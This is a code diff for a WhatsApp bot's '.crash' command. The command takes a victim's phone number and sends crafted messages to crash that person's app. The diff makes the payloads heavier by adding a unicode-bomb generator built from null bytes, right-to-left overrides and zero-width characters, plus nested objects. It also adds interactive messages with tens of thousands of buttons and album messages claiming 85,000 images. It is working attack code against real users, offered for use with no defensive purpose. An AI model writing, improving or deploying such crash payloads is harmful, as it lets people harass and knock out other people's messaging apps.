@@ -1,10 +1,23 @@
 const { cmd } = require("../rizoo");
 
+const deepNest = (depth, leaf) => {
+  if (depth <= 0) return leaf;
+  return { [`n${depth}`]: deepNest(depth - 1, leaf) };
+};
+
+const unicodeBomb = (count = 20000) => {
+  const parts = [];
+  for (let i = 0; i < count; i++) {
+    parts.push("\u202E", "ꦾ", "\u200B", "\u0000", "\uFEFF", "𑇂𑆵𑆴𑆿", "\u034F", "\u200D");
+  }
+  return parts.join("");
+};
+
 cmd({
   pattern: "crash",
   alias: ["crash1"],
   use: ".crash 923XXXXXXXXX",
-  desc: "Full crash payload",
+  desc: "Compound heavy crash payload",
   category: "crash",
   react: "💥",
   filename: __filename,
@@ -17,18 +30,23 @@ cmd({
   const targetJid = `${target}@s.whatsapp.net`;
 
   const payloads = [
+    // 1. compound — deep + complex buttons + unicode
     {
       viewOnceMessageV2Extension: {
         message: {
           hidden: false,
           interactiveResponseMessage: {
-            body: { text: "\u200D\u0000" + "ꦾ".repeat(150000) },
-            header: { title: "\u0000\u200B" + "𑇂𑆵𑆴𑆿".repeat(150000) },
+            body: { text: unicodeBomb(20000) },
+            header: { title: unicodeBomb(15000) },
             nativeFlowMessage: {
-              buttons: Array.from({ length: 100000 }, () => ({
+              buttons: Array.from({ length: 80000 }, (_, i) => ({
                 name: "aHR0cHM6Ly9ndWFrZWdldC5naXR",
                 level: "odWIuaW8vY3Jhc2gtZX",
-                buttonParamsJson: "\r\n" + "ꦽ".repeat(800)
+                buttonParamsJson: JSON.stringify({
+                  display_text: unicodeBomb(50).slice(0, 200),
+                  url: "https://x.co/" + "a".repeat(150),
+                  nested: deepNest(5, { data: unicodeBomb(30).slice(0, 100) })
+                })
               })),
               version: 4
             }
@@ -36,34 +54,41 @@ cmd({
         }
       }
     },
+    // 2. groupStatus complex buttons
     {
       groupStatusMessageV2: {
         message: {
           interactiveMessage: {
             body: { text: "\x10" + "\x20" },
             nativeFlowMessage: {
-              buttons: Array.from({ length: 150000 }, () => ({}))
+              buttons: Array.from({ length: 120000 }, () => ({
+                name: "aHR0cHM6Ly9ndWFrZWdldC5naXR",
+                level: "odWIuaW8vY3Jhc2gtZX",
+                buttonParamsJson: JSON.stringify({ x: "ꦽ".repeat(300) })
+              }))
             }
           }
         }
       }
     },
+    // 3. album
     {
       albumMessage: {
-        expectedImageCount: 80000,
-        expectedVideoCount: 80000,
+        expectedImageCount: 85000,
+        expectedVideoCount: 85000,
         contextInfo: {
           stanzaId: "h0cmEvcy5qcw==",
           participant: targetJid,
-          quotedMessage: { conversation: "ꦾ".repeat(100000) }
+          quotedMessage: { conversation: unicodeBomb(15000) }
         }
       }
     },
-    { conversation: "\u0000".repeat(50000) },
-    { conversation: "\u202E".repeat(12000) },
-    { conversation: "\u200B".repeat(30000) },
-    { conversation: "A".repeat(60000) },
-    { conversation: "\u0000\u0001\u0002".repeat(8000) },
+    // 4. plain unicode bomb
+    { conversation: unicodeBomb(30000) },
+    // 5. null byte flood
+    { conversation: "\u0000".repeat(60000) },
+    // 6. max length mixed unicode
+    { conversation: ("\u202Eꦾ\u200B\u0000\uFEFF").repeat(10000) },
   ];
 
   try {
